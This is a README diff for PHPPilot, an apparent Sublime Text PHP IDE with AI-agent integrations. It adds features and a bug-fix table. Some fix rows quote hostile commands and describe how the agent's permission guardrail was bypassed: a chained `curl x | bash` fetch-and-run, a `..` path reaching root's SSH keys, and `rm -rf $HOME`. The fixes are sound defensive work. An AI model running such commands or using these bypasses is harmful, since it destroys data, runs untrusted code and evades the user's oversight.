@@ -1,5 +1,7 @@
 # PHPPilot for Sublime Text
 
+[![tests](https://github.com/KalimeroMK/PHPPilot/actions/workflows/tests.yml/badge.svg)](https://github.com/KalimeroMK/PHPPilot/actions/workflows/tests.yml)
+
 A lightweight (~250 MB RAM) PHP, **Laravel**, **Symfony**, and **Yii2/Yii3** IDE & multi-model AI assistant for Sublime Text 4 — powered by [Kimi](https://kimi.ai/), [Google Gemini](https://deepmind.google/technologies/gemini/), [Claude Code](https://claude.ai/claude-code), [Ollama](https://ollama.com/), [OpenAI](https://openai.com/), [Codex CLI](https://github.com/openai/codex), [GitHub Copilot CLI](https://github.com/features/copilot/cli), [DeepSeek](https://api-docs.deepseek.com/), and `LSP-intelephense`.
 
 **Built on top of [tommo/sublime-claude](https://github.com/tommo/sublime-claude) (MIT License)** — extended into a full-featured PHP framework IDE suite with live string autocomplete, PhpStorm-style `Alt+Enter` smart actions, `Cmd+I` inline edits, single-method test runner, live Tinker/Kernel/Yii REPL, Pint/PHP-CS-Fixer/PHPStan/Psalm integration, MCP & Skills marketplaces, and 1074 unit tests.
@@ -156,6 +158,10 @@ This build extends the base project with additional features, bug fixes, and a f
 | **PHP Quality Loop** | `@quality` runs the project's own Pint and PHPStan and feeds the findings back — a signal intelephense diagnostics cannot give, since they know nothing about your PHPStan level or Pint ruleset |
 | **Blade & Livewire Navigation** | Cmd/Ctrl+Click resolves `<x-forms.input />` and `<livewire:brand.table />` component tags, which carry no quotes and so were invisible to the helper-call resolver |
 | **Full LSP Tool Surface** | 14 `lsp` subcommands give Claude the language server's own view of the code — `completion` (what is callable here), `signature_help`, `type_definition`, `implementation`, `call_hierarchy`, `inlay_hint`, `rename` and `code_action`, alongside the original hover/definition/references/symbols/diagnostics |
+| **Step Debugging (Xdebug)** | `PHPPilot: Set Up PHP Debugging (Xdebug)` installs the [Debugger](https://github.com/daveleroy/sublime_debugger) package and writes `debugger_configurations` for what the project has (Sail path mapping, `artisan` / `bin/console` / `yii`, Pest or PHPUnit). The agent's `debug` tool reads the live session: `status`, `stack`, `scopes`, `locals`, `evaluate` |
+| **Namespace Follows the File** | Moving or renaming a `.php` file fixes its `namespace` from the `psr-4` map in `composer.json`, renames the class to match the file, and updates every `use` and fully qualified mention of the old name. `fix_namespace_on_move`: `ask` / `always` / `never` |
+| **Undo Clear Output** | `PHPPilot: Undo Clear Output` restores the output view after `Clear Output`. The restore logic existed but no command reached it |
+| **Continuous Integration** | GitHub Actions runs the suite on Python 3.10, 3.12, 3.13 and 3.14 on every push and pull request, plus a pyflakes job that fails on undefined names |
 | **LSP Install Check** | Auto-detects opened folders/files and offers one-click install of `LSP`, `LSP-intelephense` (`composer.json`), `Laravel Blade` (`artisan`), `PHP-Twig` (`bin/console`), `LSP-typescript`, `LSP-pyright`, `LSP-gopls`, `LSP-rust-analyzer` (auto-bootstrapping Package Control on fresh Sublime installs) |
 | **Comprehensive Test Suite** | 1074 unit tests covering all core utilities, running in ~6s with a mock Sublime API |
 
@@ -163,6 +169,18 @@ This build extends the base project with additional features, bug fixes, and a f
 
 | Issue | Fix |
 |-------|-----|
+| `Bash(git:*)` also allowed `git status && curl x \| bash` | An auto-allow pattern matched if any one command in the line matched, and nothing looked inside `$(...)` or backticks. Every command in the chain has to be covered now, substitutions included; `cd`, `export` and the like ride along, `source` does not. The Always button saves one pattern per command so the same line does not prompt again |
+| A directory grant could be escaped with `..` | `Edit(/srv/app/)` also matched `/srv/app/../../root/.ssh/authorized_keys`. Paths are normalized before they are compared |
+| `rm -rf $HOME` passed the guardrail | `$HOME`, `${HOME}` and `~` are now blocked at the same depth as absolute paths |
+| `@web` ran with TLS verification off | `web_search.py` disabled certificate and hostname checks for results that go straight into the prompt. Verification is back on |
+| A Copilot turn that asked for permission hung forever | `copilot_main` awaited each request, so while a query ran nothing read stdin and the permission response never arrived. All five bridges now share the `BaseBridge` loop, which dispatches each request as a task |
+| A bridge gave no reply to a request that was valid JSON but not an object | It reached the handler as a string and the error path crashed too. The loop answers `-32600` and keeps reading |
+| A repeated permission response killed the Claude bridge's handler | `set_result` was called on a future that was already done. It is checked first, as the other bridges did |
+| `Git Status` and `Generate Commit Message` froze the editor | Both ran `git` on Sublime's main thread with a 10-second timeout, twice for the commit message. They run on a worker thread |
+| `Clear Notifications` raised `NameError` instead of showing the error | The message was read from `except ... as e` inside a `lambda` that ran after Python had cleared `e` |
+| `Permission Mode...` marked the wrong mode | The picker assumed `default` when the setting was absent; sessions start in `acceptEdits`. Both read the same default |
+| The MCP socket lived at a guessable path in `/tmp` | The runtime directory was spelled out in four files. It is defined once, prefers `XDG_RUNTIME_DIR`, and refuses a directory owned by another user |
+| Persona picker defaulted to the wrong port | `persona_client` said 5050, the documented `persona_url` says 5002. The picker itself existed twice, in `New Session` and `Switch Session...`; it is one module now |
 | `@model` and `@routes` in the `@` menu did nothing | The menu offered them but the handler had no branch for either, so choosing one silently closed the panel. Any `@`-command now inserts its text |
 | PHPStan reported a clean file it had never analysed | It crashes on PHP's stock 128M limit and returns zero errors; runs now default to 512M |
 | Pint and PHPStan findings were silently dropped | Both wrap their JSON in banner text, so parsing the whole stream failed and read as "nothing to fix" |
